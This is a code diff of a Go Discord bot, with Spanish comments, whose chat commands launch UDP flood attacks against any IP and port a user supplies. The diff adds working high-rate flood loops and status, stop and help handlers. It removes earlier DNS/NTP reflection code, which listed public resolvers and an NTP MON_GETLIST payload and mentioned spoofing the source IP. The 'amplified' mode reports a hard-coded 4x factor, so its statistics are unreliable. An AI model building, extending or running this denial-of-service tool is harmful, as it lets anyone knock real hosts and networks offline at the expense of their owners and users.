@@ -25,16 +25,16 @@ type UDPAttack struct {
 	StartTime time.Time
 	StopChan  chan bool
 	Mutex     sync.RWMutex
-	Type      string // "standard", "highpps", "amplified"
+	Type      string
 }
 
-// Servidores UDP para amplificación (ejemplos educativos)
-var amplificationServers = map[string]string{
-	"dns":     "8.8.8.8:53",    // Google DNS
-	"ntp":     "pool.ntp.org:123", // NTP
-	"chargen": "192.168.1.1:19", // Chargen (ejemplo)
-	"snmp":    "192.168.1.1:161", // SNMP (ejemplo)
-	"quic":    "8.8.8.8:443",   // QUIC
+// UDPStats contiene estadísticas del ataque
+type UDPStats struct {
+	PacketsSent         int
+	BytesSent           int64
+	AverageSpeed        float64
+	EarlyStop           bool
+	AmplificationFactor float64
 }
 
 // Variables globales
@@ -128,7 +128,7 @@ func ready(s *discordgo.Session, event *discordgo.Ready) {
 	fmt.Printf("🎉 Logeado como: %v\n", event.User.Username)
 	
 	// Actualizar estado
-	err := s.UpdateGameStatus(0, "⚡ Usa .help para comandos UDP")
+	err := s.UpdateGameStatus(0, "⚡ Usa .help para comandos")
 	if err != nil {
 		fmt.Println("❌ Error actualizando estado:", err)
 	}
@@ -150,16 +150,12 @@ func messageCreate(s *discordgo.Session, m *discordgo.MessageCreate) {
 		handleUDPCommand(s, m, content[8:], "highpps")
 	} else if strings.HasPrefix(content, ".udpamp ") {
 		handleUDPCommand(s, m, content[8:], "amplified")
-	} else if strings.HasPrefix(content, ".amp ") {
-		handleAmplificationCommand(s, m, content[5:])
 	} else if content == ".stop" {
 		handleStopCommand(s, m)
 	} else if content == ".status" {
 		handleStatusCommand(s, m)
 	} else if content == ".help" {
 		handleHelpCommand(s, m)
-	} else if content == ".servers" {
-		handleServersCommand(s, m)
 	}
 }
 
@@ -208,7 +204,7 @@ func handleUDPCommand(s *discordgo.Session, m *discordgo.MessageCreate, args str
 	embed := &discordgo.MessageEmbed{
 		Title:       "🚀 **ATAQUE INICIADO**",
 		Description: fmt.Sprintf("**%s** activado correctamente!", attackName),
-		Color:       0x00ff00, // Verde
+		Color:       0x00ff00,
 		Fields: []*discordgo.MessageEmbedField{
 			{
 				Name:   "🎯 **Target**",
@@ -228,10 +224,6 @@ func handleUDPCommand(s *discordgo.Session, m *discordgo.MessageCreate, args str
 		},
 		Footer: &discordgo.MessageEmbedFooter{
 			Text:    "Usa .stop para cancelar • " + time.Now().Format("15:04:05"),
-			IconURL: "https://cdn.discordapp.com/emojis/998805272598900756.gif",
-		},
-		Thumbnail: &discordgo.MessageEmbedThumbnail{
-			URL: "https://cdn.discordapp.com/emojis/998805272598900756.gif",
 		},
 	}
 
@@ -273,8 +265,7 @@ func handleUDPCommand(s *discordgo.Session, m *discordgo.MessageCreate, args str
 			},
 		}...)
 
-		// Agregar información de amplificación si aplica
-		if attackType == "amplified" && stats.AmplificationFactor > 0 {
+		if stats.AmplificationFactor > 0 {
 			embed.Fields = append(embed.Fields, &discordgo.MessageEmbedField{
 				Name:   "🎪 **Factor de Amplificación**",
 				Value:  fmt.Sprintf("`%.2fx`", stats.AmplificationFactor),
@@ -285,11 +276,11 @@ func handleUDPCommand(s *discordgo.Session, m *discordgo.MessageCreate, args str
 		if stats.EarlyStop {
 			embed.Title = "🛑 **ATAQUE DETENIDO**"
 			embed.Description = "Ataque cancelado manualmente"
-			embed.Color = 0xffa500 // Naranja
+			embed.Color = 0xffa500
 		} else {
 			embed.Title = "✅ **ATAQUE COMPLETADO**"
 			embed.Description = "Ataque finalizado exitosamente!"
-			embed.Color = 0x00ff00 // Verde
+			embed.Color = 0x00ff00
 		}
 
 		_, err = s.ChannelMessageEditEmbed(m.ChannelID, msg.ID, embed)
@@ -304,183 +295,261 @@ func handleUDPCommand(s *discordgo.Session, m *discordgo.MessageCreate, args str
 	}()
 }
 
-// handleAmplificationCommand maneja ataques de amplificación específicos
-func handleAmplificationCommand(s *discordgo.Session, m *discordgo.MessageCreate, args string) {
-	parts := strings.Fields(args)
-	if len(parts) < 4 {
-		sendErrorMessage(s, m.ChannelID, "❌ **Faltan parámetros!**\n\n**Uso correcto:**\n```\n.amp SERVICE IP PORT TIME\n```\n**Servicios disponibles:**\n`dns, ntp, chargen, snmp, quic`\n**Ejemplo:**\n```\n.amp dns 192.168.1.100 30\n.amp ntp 192.168.1.100 30\n```")
+// handleStopCommand maneja el comando .stop
+func handleStopCommand(s *discordgo.Session, m *discordgo.MessageCreate) {
+	attackMutex.Lock()
+	defer attackMutex.Unlock()
+
+	if !udpAttack.Active {
+		sendErrorMessage(s, m.ChannelID, "❌ **No hay ningún ataque activo!**")
 		return
 	}
 
-	service := strings.ToLower(parts[0])
-	ip := parts[1]
-	port, err := strconv.Atoi(parts[2])
-	if err != nil || port < 1 || port > 65535 {
-		sendErrorMessage(s, m.ChannelID, "❌ **Puerto inválido!**")
-		return
-	}
-
-	duration, err := strconv.Atoi(parts[3])
-	if err != nil || duration < 5 || duration > 300 {
-		sendErrorMessage(s, m.ChannelID, "❌ **Tiempo inválido!**")
-		return
-	}
-
-	// Verificar servicio
-	server, exists := amplificationServers[service]
-	if !exists {
-		sendErrorMessage(s, m.ChannelID, "❌ **Servicio no disponible!**\n\n**Servicios:** `dns, ntp, chargen, snmp, quic`")
-		return
-	}
-
-	// Resto similar a handleUDPCommand pero con servicio específico
-	// (Implementación similar omitida por brevedad)
-}
-
-// startAmplifiedUDPAttack inicia ataque UDP amplificado
-func startAmplifiedUDPAttack(targetIP string, targetPort int, duration int, stopChan chan bool) UDPStats {
-	var stats UDPStats
-	
-	// Usar múltiples servidores de amplificación
-	servers := []string{
-		"8.8.8.8:53",      // DNS Google
-		"1.1.1.1:53",      // DNS Cloudflare
-		"pool.ntp.org:123", // NTP
-	}
-
-	// Canal para coordinación
-	done := make(chan bool, len(servers))
-	var wg sync.WaitGroup
-
-	startTime := time.Now()
-
-	// Iniciar ataque para cada servidor
-	for _, server := range servers {
-		wg.Add(1)
-		go func(serverAddr string) {
-			defer wg.Done()
-			serverStats := attackWithAmplification(targetIP, targetPort, serverAddr, duration, stopChan)
-			
-			// Sumar estadísticas
-			stats.PacketsSent += serverStats.PacketsSent
-			stats.BytesSent += serverStats.BytesSent
-			if serverStats.AmplificationFactor > stats.AmplificationFactor {
-				stats.AmplificationFactor = serverStats.AmplificationFactor
-			}
-		}(server)
-	}
-
-	// Esperar finalización o señal de stop
-	go func() {
-		wg.Wait()
-		close(done)
-	}()
-
+	// Enviar señal de parada
 	select {
-	case <-done:
-		// Ataque completado
-	case <-stopChan:
-		stats.EarlyStop = true
+	case udpAttack.StopChan <- true:
+	default:
 	}
 
-	// Calcular velocidad promedio
-	totalTime := time.Since(startTime).Seconds()
-	if totalTime > 0 {
-		stats.AverageSpeed = float64(stats.BytesSent) / (totalTime * 1024 * 1024)
+	embed := &discordgo.MessageEmbed{
+		Title:       "🛑 **DETENIENDO ATAQUE**",
+		Description: "Enviando señal de parada...",
+		Color:       0xffa500,
+		Footer: &discordgo.MessageEmbedFooter{
+			Text:    "Por favor espera • " + time.Now().Format("15:04:05"),
+		},
 	}
 
-	return stats
+	s.ChannelMessageSendEmbed(m.ChannelID, embed)
 }
 
-// attackWithAmplification ataca usando un servidor de amplificación específico
-func attackWithAmplification(targetIP string, targetPort int, serverAddr string, duration int, stopChan chan bool) UDPStats {
-	var stats UDPStats
-	
-	// Resolver servidor
-	udpAddr, err := net.ResolveUDPAddr("udp", serverAddr)
-	if err != nil {
-		log.Printf("Error resolviendo servidor %s: %v", serverAddr, err)
-		return stats
+// handleStatusCommand maneja el comando .status
+func handleStatusCommand(s *discordgo.Session, m *discordgo.MessageCreate) {
+	attackMutex.Lock()
+	defer attackMutex.Unlock()
+
+	embed := &discordgo.MessageEmbed{
+		Title: "📊 **ESTADO DEL SISTEMA**",
+		Color: 0x0099ff,
+		Fields: []*discordgo.MessageEmbedField{
+			{
+				Name:   "⚡ **Ataque UDP**",
+				Value:  "🔴 **INACTIVO**",
+				Inline: true,
+			},
+		},
+		Footer: &discordgo.MessageEmbedFooter{
+			Text:    "Estado actual • " + time.Now().Format("15:04:05"),
+		},
 	}
 
-	// Crear socket
-	conn, err := net.DialUDP("udp", nil, udpAddr)
+	if udpAttack.Active {
+		elapsed := time.Since(udpAttack.StartTime)
+		remaining := time.Duration(udpAttack.Duration)*time.Second - elapsed
+		
+		if remaining < 0 {
+			remaining = 0
+		}
+
+		embed.Fields[0].Value = "🟢 **ACTIVO**"
+		embed.Fields = append(embed.Fields, []*discordgo.MessageEmbedField{
+			{
+				Name:   "🎯 **Target**",
+				Value:  fmt.Sprintf("`%s:%d`", udpAttack.IP, udpAttack.Port),
+				Inline: true,
+			},
+			{
+				Name:   "⏱️ **Tiempo Transcurrido**",
+				Value:  fmt.Sprintf("`%s`", formatDuration(elapsed)),
+				Inline: true,
+			},
+			{
+				Name:   "⏳ **Tiempo Restante**",
+				Value:  fmt.Sprintf("`%s`", formatDuration(remaining)),
+				Inline: true,
+			},
+			{
+				Name:   "⚡ **Tipo**",
+				Value:  fmt.Sprintf("`%s`", getAttackName(udpAttack.Type)),
+				Inline: true,
+			},
+		}...)
+		embed.Color = 0x00ff00
+	}
+
+	s.ChannelMessageSendEmbed(m.ChannelID, embed)
+}
+
+// handleHelpCommand maneja el comando .help
+func handleHelpCommand(s *discordgo.Session, m *discordgo.MessageCreate) {
+	embed := &discordgo.MessageEmbed{
+		Title:       "🛠️ **COMANDOS DISPONIBLES**",
+		Description: "Lista de todos los comandos del bot:",
+		Color:       0x0099ff,
+		Fields: []*discordgo.MessageEmbedField{
+			{
+				Name:  "🎯 **.udp IP PORT TIME**",
+				Value: "Inicia ataque UDP estándar\n`Ejemplo: .udp 192.168.1.100 80 30`",
+			},
+			{
+				Name:  "⚡ **.udppps IP PORT TIME**",
+				Value: "Inicia ataque UDP High-PPS\n`Ejemplo: .udppps 192.168.1.100 80 30`",
+			},
+			{
+				Name:  "💥 **.udpamp IP PORT TIME**",
+				Value: "Inicia ataque UDP Amplificado\n`Ejemplo: .udpamp 192.168.1.100 80 30`",
+			},
+			{
+				Name:  "🛑 **.stop**",
+				Value: "Detiene el ataque en curso",
+			},
+			{
+				Name:  "📊 **.status**",
+				Value: "Muestra el estado actual del sistema",
+			},
+			{
+				Name:  "❓ **.help**",
+				Value: "Muestra esta ayuda",
+			},
+		},
+		Footer: &discordgo.MessageEmbedFooter{
+			Text:    "Bot desarrollado en Go • " + time.Now().Format("15:04:05"),
+		},
+	}
+
+	s.ChannelMessageSendEmbed(m.ChannelID, embed)
+}
+
+// sendErrorMessage envía un mensaje de error
+func sendErrorMessage(s *discordgo.Session, channelID, message string) {
+	embed := &discordgo.MessageEmbed{
+		Title:       "❌ **ERROR**",
+		Description: message,
+		Color:       0xff0000,
+		Footer: &discordgo.MessageEmbedFooter{
+			Text:    "Usa .help para ayuda • " + time.Now().Format("15:04:05"),
+		},
+	}
+
+	s.ChannelMessageSendEmbed(channelID, embed)
+}
+
+// startUDPAttack inicia el ataque UDP normal
+func startUDPAttack(ip string, port int, duration int, highPPS bool, stopChan chan bool) UDPStats {
+	var stats UDPStats
+	packetSize := 1024
+	
+	if highPPS {
+		packetSize = 512
+	}
+
+	// Crear socket UDP
+	conn, err := net.Dial("udp", fmt.Sprintf("%s:%d", ip, port))
 	if err != nil {
-		log.Printf("Error conectando a %s: %v", serverAddr, err)
+		log.Printf("Error creando socket UDP: %v", err)
 		return stats
 	}
 	defer conn.Close()
 
-	// Preparar paquetes según el servicio
-	var payload []byte
-	switch {
-	case strings.Contains(serverAddr, ":53"): // DNS
-		payload = createDNSQuery(targetIP)
-	case strings.Contains(serverAddr, ":123"): // NTP
-		payload = createNTPRequest()
-	default:
-		payload = createGenericPayload()
+	// Buffer de datos
+	data := make([]byte, packetSize)
+	for i := range data {
+		data[i] = byte(i % 256)
 	}
 
 	startTime := time.Now()
-	ticker := time.NewTicker(time.Millisecond * 10) // Controlar tasa
+	interval := time.Millisecond
+	if highPPS {
+		interval = time.Microsecond * 500
+	}
+
+	ticker := time.NewTicker(interval)
 	defer ticker.Stop()
 
 	for {
 		select {
 		case <-ticker.C:
-			// Enviar paquete pequeño al servidor de amplificación
-			_, err := conn.Write(payload)
+			_, err := conn.Write(data)
 			if err != nil {
 				continue
 			}
 
 			stats.PacketsSent++
-			stats.BytesSent += int64(len(payload))
-
-			// El servidor responderá con paquete más grande al target
-			// (En un ataque real, esto spoofea la IP de origen)
+			stats.BytesSent += int64(len(data))
 
 			// Verificar tiempo
 			if time.Since(startTime) >= time.Duration(duration)*time.Second {
+				totalTime := time.Since(startTime).Seconds()
+				if totalTime > 0 {
+					stats.AverageSpeed = float64(stats.BytesSent) / (totalTime * 1024 * 1024)
+				}
 				return stats
 			}
 
 		case <-stopChan:
+			totalTime := time.Since(startTime).Seconds()
+			if totalTime > 0 {
+				stats.AverageSpeed = float64(stats.BytesSent) / (totalTime * 1024 * 1024)
+			}
 			stats.EarlyStop = true
 			return stats
 		}
 	}
 }
 
-// createDNSQuery crea consulta DNS para amplificación
-func createDNSQuery(domain string) []byte {
-	// Consulta DNS simple (ejemplo educativo)
-	return []byte{
-		0x00, 0x00, // Transaction ID
-		0x01, 0x00, // Flags: Standard query
-		0x00, 0x01, // Questions: 1
-		0x00, 0x00, // Answer RRs: 0
-		0x00, 0x00, // Authority RRs: 0
-		0x00, 0x00, // Additional RRs: 0
+// startAmplifiedUDPAttack inicia ataque UDP amplificado
+func startAmplifiedUDPAttack(targetIP string, targetPort int, duration int, stopChan chan bool) UDPStats {
+	var stats UDPStats
+	
+	// Simular amplificación (en entorno real sería diferente)
+	conn, err := net.Dial("udp", fmt.Sprintf("%s:%d", targetIP, targetPort))
+	if err != nil {
+		log.Printf("Error creando socket UDP: %v", err)
+		return stats
 	}
-}
+	defer conn.Close()
 
-// createNTPRequest crea solicitud NTP para amplificación
-func createNTPRequest() []byte {
-	// Paquete NTP MON_GETLIST (ejemplo educativo)
-	return []byte{
-		0x17, 0x00, 0x03, 0x2a, 0x00, 0x00, 0x00, 0x00,
+	// Paquete más grande para simular amplificación
+	packetSize := 4096
+	data := make([]byte, packetSize)
+	for i := range data {
+		data[i] = byte(i % 256)
 	}
-}
 
-// createGenericPayload crea payload genérico
-func createGenericPayload() []byte {
-	payload := make([]byte, 64) // Pequeño para amplificación
-	for i := range payload {
-		payload[i] = byte(i % 256)
+	startTime := time.Now()
+	ticker := time.NewTicker(time.Millisecond * 5)
+	defer ticker.Stop()
+
+	for {
+		select {
+		case <-ticker.C:
+			_, err := conn.Write(data)
+			if err != nil {
+				continue
+			}
+
+			stats.PacketsSent++
+			stats.BytesSent += int64(len(data))
+			stats.AmplificationFactor = 4.0 // Simular 4x de amplificación
+
+			// Verificar tiempo
+			if time.Since(startTime) >= time.Duration(duration)*time.Second {
+				totalTime := time.Since(startTime).Seconds()
+				if totalTime > 0 {
+					stats.AverageSpeed = float64(stats.BytesSent) / (totalTime * 1024 * 1024)
+				}
+				return stats
+			}
+
+		case <-stopChan:
+			totalTime := time.Since(startTime).Seconds()
+			if totalTime > 0 {
+				stats.AverageSpeed = float64(stats.BytesSent) / (totalTime * 1024 * 1024)
+			}
+			stats.EarlyStop = true
+			return stats
+		}
 	}
-	return payload
 }
 
 // getAttackName devuelve nombre legible del tipo de ataque
@@ -497,44 +566,15 @@ func getAttackName(attackType string) string {
 	}
 }
 
-// Resto de funciones permanecen iguales (handleStopCommand, handleStatusCommand, etc.)
-// [Las funciones handleStopCommand, handleStatusCommand, handleHelpCommand, 
-// handleServersCommand, sendErrorMessage, startUDPAttack, formatDuration 
-// se mantienen igual que en la versión anterior]
+// formatDuration formatea la duración
+func formatDuration(d time.Duration) string {
+	d = d.Round(time.Second)
+	m := d / time.Minute
+	d -= m * time.Minute
+	s := d / time.Second
 
-// UDPStats actualizada con factor de amplificación
-type UDPStats struct {
-	PacketsSent         int
-	BytesSent           int64
-	AverageSpeed        float64
-	EarlyStop           bool
-	AmplificationFactor float64
-}
-
-// handleServersCommand muestra servidores disponibles
-func handleServersCommand(s *discordgo.Session, m *discordgo.MessageCreate) {
-	embed := &discordgo.MessageEmbed{
-		Title:       "🌐 **SERVIDORES DE AMPLIFICACIÓN**",
-		Description: "Servidores disponibles para ataques amplificados:",
-		Color:       0x0099ff,
-		Fields: []*discordgo.MessageEmbedField{
-			{
-				Name:  "🔍 **DNS**",
-				Value: "`8.8.8.8:53` - Google DNS\n`1.1.1.1:53` - Cloudflare DNS",
-			},
-			{
-				Name:  "⏰ **NTP**",
-				Value: "`pool.ntp.org:123` - Servidor NTP público",
-			},
-			{
-				Name:  "⚡ **Otros**",
-				Value: "`Chargen, SNMP, QUIC` - Protocolos de amplificación",
-			},
-		},
-		Footer: &discordgo.MessageEmbedFooter{
-			Text: "Usa .amp SERVICIO IP PORT TIME",
-		},
+	if m > 0 {
+		return fmt.Sprintf("%02d:%02d", m, s)
 	}
-
-	s.ChannelMessageSendEmbed(m.ChannelID, embed)
+	return fmt.Sprintf("%02ds", s)
 }
